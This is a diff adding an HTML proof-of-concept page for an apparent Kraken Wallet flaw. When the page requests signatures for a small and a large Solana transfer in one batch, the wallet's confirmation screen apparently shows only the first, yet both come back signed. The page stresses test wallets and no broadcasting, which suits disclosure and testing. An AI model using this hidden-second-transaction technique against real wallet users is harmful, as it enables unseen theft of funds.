@@ -1,0 +1,124 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>KMW-F-01 PoC - Solana batch signing</title>
+<style>
+  body { font: 15px/1.45 -apple-system, system-ui, sans-serif; margin: 16px; color: #111; }
+  h1 { font-size: 18px; margin: 0 0 4px; }
+  p.note { color: #555; font-size: 13px; margin: 0 0 14px; }
+  label { display: block; font-size: 13px; margin-top: 10px; color: #333; }
+  input { width: 100%; box-sizing: border-box; padding: 8px; font: 13px ui-monospace, monospace; border: 1px solid #bbb; border-radius: 6px; }
+  button { margin-top: 12px; padding: 10px 14px; font-size: 15px; border-radius: 8px; border: 0; background: #5741d9; color: #fff; width: 100%; }
+  button:disabled { background: #aaa; }
+  pre { background: #f4f4f6; padding: 10px; border-radius: 6px; font-size: 12px; white-space: pre-wrap; word-break: break-all; }
+  .ok { color: #0a7a2f; font-weight: 600; }
+  .bad { color: #b00020; font-weight: 600; }
+</style>
+</head>
+<body>
+<h1>KMW-F-01: Solana signAllTransactions PoC</h1>
+<p class="note">Test wallet only. Both transfers go to addresses you control. This page never broadcasts. It only requests signatures and verifies them locally.</p>
+
+<button id="connect">Connect</button>
+
+<label>Wallet public key (filled after connect)</label>
+<input id="from" readonly>
+
+<label>Address A: small transfer (lamports)</label>
+<input id="toA" placeholder="your address A">
+<input id="amtA" value="1000">
+
+<label>Address B: large transfer (lamports)</label>
+<input id="toB" placeholder="your address B">
+<input id="amtB" value="5000000">
+
+<label>Mainnet RPC used only for getLatestBlockhash</label>
+<input id="rpc" value="https://api.mainnet-beta.solana.com">
+
+<button id="run" disabled>Run signAllTransactions</button>
+
+<pre id="log">Waiting...</pre>
+
+<script src="https://cdn.jsdelivr.net/npm/@solana/web3.js@1.98.0/lib/index.iife.min.js"></script>
+<script src="https://cdn.jsdelivr.net/npm/tweetnacl@1.0.3/nacl-fast.min.js"></script>
+<script>
+  const { PublicKey, SystemProgram, TransactionMessage, VersionedTransaction, Connection } = solanaWeb3;
+  const $ = id => document.getElementById(id);
+  const out = [];
+  const log = (msg, cls) => {
+    out.push(cls ? `<span class="${cls}">${msg}</span>` : msg);
+    $('log').innerHTML = out.join('\n');
+  };
+  const hex = u8 => Array.from(u8, b => b.toString(16).padStart(2, '0')).join('');
+
+  let provider = null;
+  let owner = null;
+
+  $('connect').onclick = async () => {
+    out.length = 0;
+    provider = window.solana;
+    if (!provider) { log('window.solana not found - open this page in the Kraken Wallet in-app browser.', 'bad'); return; }
+    log(`provider found (isKrakenWallet=${!!provider.isKrakenWallet})`);
+    try {
+      const res = await provider.connect();
+      owner = new PublicKey(res.publicKey.toString());
+      $('from').value = owner.toBase58();
+      $('run').disabled = false;
+      log('connected: ' + owner.toBase58(), 'ok');
+    } catch (e) {
+      log('connect failed: ' + (e && e.message || e), 'bad');
+    }
+  };
+
+  function buildTransfer(to, lamports, blockhash) {
+    const msg = new TransactionMessage({
+      payerKey: owner,
+      recentBlockhash: blockhash,
+      instructions: [SystemProgram.transfer({ fromPubkey: owner, toPubkey: to, lamports })],
+    }).compileToV0Message();
+    return new VersionedTransaction(msg);
+  }
+
+  $('run').onclick = async () => {
+    out.length = 0;
+    try {
+      const toA = new PublicKey($('toA').value.trim());
+      const toB = new PublicKey($('toB').value.trim());
+      const amtA = Number($('amtA').value);
+      const amtB = Number($('amtB').value);
+
+      const conn = new Connection($('rpc').value.trim(), 'confirmed');
+      const { blockhash } = await conn.getLatestBlockhash();
+      log('blockhash: ' + blockhash);
+
+      const tx0 = buildTransfer(toA, amtA, blockhash);
+      const tx1 = buildTransfer(toB, amtB, blockhash);
+      log(`tx[0]: ${amtA} lamports -> ${toA.toBase58()}`);
+      log(`tx[1]: ${amtB} lamports -> ${toB.toBase58()}`);
+      log('calling window.solana.signAllTransactions([tx0, tx1]) - check what the confirmation screen shows...');
+
+      const signed = await provider.signAllTransactions([tx0, tx1]);
+      log(`wallet returned ${signed.length} transaction(s)`);
+
+      signed.forEach((s, i) => {
+        // Re-deserialize with this page's library so verification does not depend on provider classes.
+        const tx = VersionedTransaction.deserialize(s.serialize());
+        const sig = tx.signatures[0];
+        const valid = nacl.sign.detached.verify(tx.message.serialize(), sig, owner.toBytes());
+        const ix = tx.message.compiledInstructions[0];
+        const dest = tx.message.staticAccountKeys[ix.accountKeyIndexes[1]].toBase58();
+        log(`tx[${i}] -> ${dest}`);
+        log(`  signature: ${hex(sig)}`);
+        log(`  Ed25519 valid for ${owner.toBase58()}: ${valid}`, valid ? 'ok' : 'bad');
+      });
+
+      log('\nNothing was broadcast. If tx[1] has a valid signature but the confirmation screen only showed tx[0], the issue is reproduced.');
+    } catch (e) {
+      log('error: ' + (e && e.message || e), 'bad');
+    }
+  };
+</script>
+</body>
+</html>
